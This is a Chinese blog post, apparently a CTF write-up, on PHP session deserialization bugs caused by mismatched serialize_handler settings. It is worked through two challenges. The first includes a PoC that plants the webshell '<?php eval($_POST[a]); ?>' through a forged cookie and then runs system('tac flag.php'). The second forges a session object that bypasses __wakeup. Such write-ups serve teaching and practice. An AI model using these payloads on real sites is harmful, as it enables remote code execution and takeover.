@@ -1,0 +1,64 @@
+{
+  "title": "记一次session反序列化",
+  "date": "2025-02-27T01:19:22+08:00",
+  "lastmod": "2025-05-07T23:44:30+08:00",
+  "draft": false,
+  "url": "/2025/02/27/记一次session反序列化/",
+  "wordpress_id": 317,
+  "wordpress_source": "https://sun1028.top/2025/02/27/%e8%ae%b0%e4%b8%80%e6%ac%a1session%e5%8f%8d%e5%ba%8f%e5%88%97%e5%8c%96/",
+  "description": "Session的序列化 当用户通过PHP的$_SESSION变量存储数据时，PHP会自动将这些数据序列化（即转 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">Session的序列化</h1>
+<p class="wp-block-paragraph">当用户通过PHP的$_SESSION变量存储数据时，PHP会自动将这些数据序列化（即转换成字符串）并存储在服务器端的Session文件或其他Session存储介质中。序列化的格式通常是可以通过serialize()函数手动生成的格式</p>
+<p class="wp-block-paragraph">当用户再次访问Session数据时，PHP会自动从服务器端读取Session文件，并通过unserialize()函数将数据转换回原始格式。这样，开发者可以像操作普通变量一样处理$_SESSION中的数据</p>
+<h2 class="wp-block-heading">怎么利用？</h2>
+<p class="wp-block-paragraph">Session反序列化存在潜在的<strong>安全隐患</strong>，尤其是在数据没有经过适当验证的情况下，可能会导致<strong>反序列化漏洞</strong>，可能通过伪造的序列化数据或操纵Session内容，使反序列化的对象触发任意代码执行（RCE），达到我们想要的目的</p>
+<p class="wp-block-paragraph">这个主要是还得题上见</p>
+<h2 class="wp-block-heading">例题1</h2>
+<pre class="wp-block-preformatted">/index.php<br/>&lt;?php<br/>​<br/>    error_reporting(0);<br/>    session_start();<br/>    //超过5次禁止登陆<br/>    if(isset($_SESSION['limit'])){<br/>        $_SESSION['limti']&gt;5?die("登陆失败次数超过限制"):$_SESSION['limit']=base64_decode($_COOKIE['limit']);<br/>        $_COOKIE['limit'] = base64_encode(base64_decode($_COOKIE['limit']) +1);<br/>    }else{<br/>         setcookie("limit",base64_encode('1'));<br/>         $_SESSION['limit']= 1;<br/>    }<br/>    <br/>?&gt;<br/>​<br/>​<br/>&lt;!DOCTYPE html&gt;<br/>&lt;html&gt;<br/>&lt;head&gt;<br/>    &lt;meta charset="UTF-8"&gt;<br/>    &lt;meta http-equiv="X-UA-Compatible" content="IE=edge"&gt;<br/>    &lt;meta name="viewport" content="initial-scale=1,maximum-scale=1, minimum-scale=1"&gt;<br/>    &lt;meta name="viewport" content="width=device-width, initial-scale=1"&gt;<br/>    &lt;meta name="apple-mobile-web-app-capable" content="yes"&gt;<br/>    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0, minimum-scale=1.0, maximum-scale=1.0, user-scalable=no"&gt;<br/>    &lt;title&gt;ctfshow登陆&lt;/title&gt;<br/>    &lt;link href="css/style.css" rel="stylesheet"&gt;<br/>&lt;/head&gt;<br/>&lt;body&gt;<br/>​<br/>    &lt;div class="pc-kk-form"&gt;<br/>        &lt;center&gt;&lt;h1&gt;CTFshow 登陆&lt;/h1&gt;&lt;/center&gt;&lt;br&gt;&lt;br&gt;<br/>        &lt;form action="" onsubmit="return false;"&gt;<br/>            &lt;div class="pc-kk-form-list"&gt;<br/>                &lt;input id="u" type="text" placeholder="用户名"&gt;<br/>            &lt;/div&gt;<br/>            &lt;div class="pc-kk-form-list"&gt;<br/>                &lt;input id="pass" type="password" placeholder="密码"&gt;<br/>            &lt;/div&gt;<br/>            <br/>            &lt;div class="pc-kk-form-btn"&gt;<br/>                &lt;button onclick="check();"&gt;登陆&lt;/button&gt;<br/>            &lt;/div&gt;<br/>        &lt;/form&gt;<br/>    &lt;/div&gt;<br/>​<br/>​<br/>    &lt;script type="text/javascript" src="js/jquery.min.js"&gt;&lt;/script&gt;<br/>​<br/>    &lt;script&gt;<br/>​<br/>        function check(){<br/>            $.ajax({<br/>            url:'check.php',<br/>            type: 'GET',<br/>            data:{<br/>                'u':$('#u').val(),<br/>                'pass':$('#pass').val()<br/>            },<br/>            success:function(data){<br/>                alert(JSON.parse(data).msg);<br/>            },<br/>            error:function(data){<br/>                alert(JSON.parse(data).msg);<br/>            }<br/>​<br/>        });<br/>        }<br/>​<br/>​<br/>    &lt;/script&gt;<br/>​<br/>&lt;/body&gt;<br/>&lt;/html&gt;</pre>
+<p class="wp-block-paragraph">index.php中可以通过修改cookie来控制session的值</p>
+<pre class="wp-block-preformatted">/check.php<br/>&lt;?php<br/>​<br/>error_reporting(0);<br/>require_once 'inc/inc.php';<br/>$GET = array("u"=&gt;$_GET['u'],"pass"=&gt;$_GET['pass']);<br/>​<br/>​<br/>if($GET){<br/>​<br/>    $data= $db-&gt;get('admin',<br/>    [   'id',<br/>        'UserName0'<br/>    ],[<br/>        "AND"=&gt;[<br/>        "UserName0[=]"=&gt;$GET['u'],<br/>        "PassWord1[=]"=&gt;$GET['pass'] //密码必须为128位大小写字母+数字+特殊符号，防止爆破<br/>        ]<br/>    ]);<br/>    if($data['id']){<br/>        //登陆成功取消次数累计<br/>        $_SESSION['limit']= 0;<br/>        echo json_encode(array("success","msg"=&gt;"欢迎您".$data['UserName0']));<br/>    }else{<br/>        //登陆失败累计次数加1<br/>        $_COOKIE['limit'] = base64_encode(base64_decode($_COOKIE['limit'])+1);<br/>        echo json_encode(array("error","msg"=&gt;"登陆失败"));<br/>    }<br/>}</pre>
+<pre class="wp-block-preformatted">/inc.php<br/>&lt;?php<br/>error_reporting(0);<br/>ini_set('display_errors', 0);<br/>ini_set('session.serialize_handler', 'php');<br/>date_default_timezone_set("Asia/Shanghai");<br/>session_start();<br/>use \CTFSHOW\CTFSHOW; <br/>require_once 'CTFSHOW.php';<br/>$db = new CTFSHOW([<br/>    'database_type' =&gt; 'mysql',<br/>    'database_name' =&gt; 'web',<br/>    'server' =&gt; 'localhost',<br/>    'username' =&gt; 'root',<br/>    'password' =&gt; 'root',<br/>    'charset' =&gt; 'utf8',<br/>    'port' =&gt; 3306,<br/>    'prefix' =&gt; '',<br/>    'option' =&gt; [<br/>        PDO::ATTR_CASE =&gt; PDO::CASE_NATURAL<br/>    ]<br/>]);<br/>​<br/>// sql注入检查<br/>function checkForm($str){<br/>    if(!isset($str)){<br/>        return true;<br/>    }else{<br/>    return preg_match("/select|update|drop|union|and|or|ascii|if|sys|substr|sleep|from|where|0x|hex|bin|char|file|ord|limit|by|\`|\~|\!|\@|\#|\\$|\%|\^|\\|\&amp;|\*|\(|\)|\（|\）|\+|\=|\[|\]|\;|\:|\'|\"|\&lt;|\,|\&gt;|\?/i",$str);<br/>    }<br/>}<br/>​<br/>​<br/>class User{<br/>    public $username;<br/>    public $password;<br/>    public $status;<br/>    function __construct($username,$password){<br/>        $this-&gt;username = $username;<br/>        $this-&gt;password = $password;<br/>    }<br/>    function setStatus($s){<br/>        $this-&gt;status=$s;<br/>    }<br/>    function __destruct(){<br/>        file_put_contents("log-".$this-&gt;username, "使用".$this-&gt;password."登陆".($this-&gt;status?"成功":"失败")."----".date_create()-&gt;format('Y-m-d H:i:s'));<br/>    }<br/>}<br/>​<br/>/*生成唯一标志<br/>*标准的UUID格式为：xxxxxxxx-xxxx-xxxx-xxxxxx-xxxxxxxxxx(8-4-4-4-12)<br/>*/<br/>​<br/>function  uuid()  <br/>{  <br/>    $chars = md5(uniqid(mt_rand(), true));  <br/>    $uuid = substr ( $chars, 0, 8 ) . '-'<br/>            . substr ( $chars, 8, 4 ) . '-' <br/>            . substr ( $chars, 12, 4 ) . '-'<br/>            . substr ( $chars, 16, 4 ) . '-'<br/>            . substr ( $chars, 20, 12 );  <br/>    return $uuid ;  <br/>}  </pre>
+<p class="wp-block-paragraph">在/inc.php中看到了危险函数可以读</p>
+<p class="wp-block-paragraph">check.php是个登陆检查</p>
+<p class="wp-block-paragraph"><strong>php_serialize处理时内容为：</strong></p>
+<pre class="wp-block-preformatted">a:1{s:8:"username";s:5:"_sun_";} </pre>
+<p class="wp-block-paragraph"><strong>php处理时内容为：</strong></p>
+<pre class="wp-block-preformatted">username|s:5:"_sun_";</pre>
+<p class="wp-block-paragraph"><strong>主要因为<code>session.serialize_handler</code>对session处理方式的不同，引起了该反序列化漏洞</strong></p>
+<p class="wp-block-paragraph">所以就是在php处理方式下，就只会读取<code>|</code>后面的内容作为session的值</p>
+<p class="wp-block-paragraph">审计源码可以知道session的值会等于cookie的值，而且cookie的值是可控的，这就是我们利用的点，而且可以利用危险函数写入webshell</p>
+<p class="wp-block-paragraph">将写入的webshell序列化，利用处理方式的不同，在php处理的方式下将序列化的结果写入session值里，也就相，访问该木马文件即可找到flag</p>
+<p class="wp-block-paragraph">Poc</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>class User{<br/>    public $username = '1.php'; //在inc.php里设置了文件名拼接，记得添加"log-";<br/>    public $password = '&lt;?php eval($_POST[a]); ?&gt;'; //提示:flag在phpinfo里;<br/>}<br/>$user = new User();<br/>echo(base64_encode('|'.serialize($user)));<br/>?&gt;</pre>
+<pre class="wp-block-preformatted">fE86NDoiVXNlciI6Mjp7czo4OiJ1c2VybmFtZSI7czo1OiIxLnBocCI7czo4OiJwYXNzd29yZCI7czoyNToiPD9waHAgZXZhbCgkX1BPU1RbYV0pOyA/PiI7fQ==</pre>
+<p class="wp-block-paragraph">limit传一下</p>
+<p class="wp-block-paragraph">然后去check.php中看是否传入</p>
+<p class="wp-block-paragraph">然后再去访问写入的文件，以此去读</p>
+<pre class="wp-block-preformatted">/log-1.php<br/>a=system('tac flag.php');</pre>
+<h2 class="wp-block-heading">例题2</h2>
+<p class="wp-block-paragraph">其实主要就是利用处理器读取方式的不同这个漏洞进行的session伪造</p>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>处理器</th><th>对应的存储格式</th></tr></thead><tbody><tr><td>php</td><td>键名+竖线+经过序列化函数处理的值</td></tr><tr><td>php_serialize(php&gt;=5.54)</td><td>经过序列化处理的数组</td></tr><tr><td>php_binary</td><td>键名的长度对应的ASCII字符+键名+经过序列化处理的值</td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">这里用一下其他师傅的例题</p>
+<pre class="wp-block-preformatted">/index.php<br/>&lt;?php<br/>highlight_file(__FILE__);<br/>/*hint.php*/<br/>session_start();<br/>class Flag{<br/>    public $name;<br/>    public $her;<br/>    function __wakeup(){<br/>        $this-&gt;her=md5(rand(1, 10000));<br/>        if ($this-&gt;name===$this-&gt;her){<br/>            include('flag.php');<br/>            echo $flag;<br/>        }<br/>    }<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">审计一下，这边可以得到flag</p>
+<p class="wp-block-paragraph">name=her才会输出flag变量</p>
+<p class="wp-block-paragraph">只要绕过一下__wakeup到时候改一下属性个数就可以绕过了，或者用引用也是可以的</p>
+<pre class="wp-block-preformatted">/hint.php<br/>&lt;?php<br/>highlight_file(__FILE__);<br/>error_reporting(0);<br/>ini_set('session.serialize_handler', 'php_serialize');<br/>session_start();<br/>$_SESSION['a'] = $_GET['a'];<br/>?&gt;</pre>
+<p class="wp-block-paragraph">这里面给了传参的点呐</p>
+<p class="wp-block-paragraph">设置Session序列化方式：使用 ini_set(‘session.serialize_handler’, ‘php_serialize’) 将Session的序列化方式设置为 php_serialize，意味着PHP会使用默认的序列化方法来存储和检索Session数据</p>
+<p class="wp-block-paragraph">这边给a传参的值就会给到session</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>highlight_file(_FILE_);<br/>erro_reporting(0);<br/>ini_set('session.serialize_handler','php_serialize)<br/>session_start();<br/>$_SESSION['benben'] = $_GET['ben'];<br/>$_SESSION['b'] = $_GET['b'];<br/>?&gt;</pre>
+<p class="wp-block-paragraph">这里就是通过传参就是被那个session_serialize处理了</p>
+<p class="wp-block-paragraph">所以利用这个session反序列化漏洞</p>
+<pre class="wp-block-preformatted">通过index.php构造常规的序列化字符串<br/>&lt;?php<br/>class Flag{<br/>public $name;<br/>public $her<br/>}<br/>$a = new Flag();<br/>$a-&gt;name = &amp;$a-&gt;her;<br/>echo serialize($a)<br/>?&gt;<br/>//O:4:"Flag":2:{s:4:"name";N;s:3:"her";R:2;}</pre>
+<p class="wp-block-paragraph">这边利用引用绕过一下__wakeup就OK了</p>
+<pre class="wp-block-preformatted">|O:4:"Flag":2:{s:4:"name";N;s:3:"her";R:2;}</pre>
+<p class="wp-block-paragraph">这样就可以了，最后它就会读到这个，相当于伪造完成了</p>
+<p class="wp-block-paragraph">最后返回index.php刷新一下就OK了</p>
+
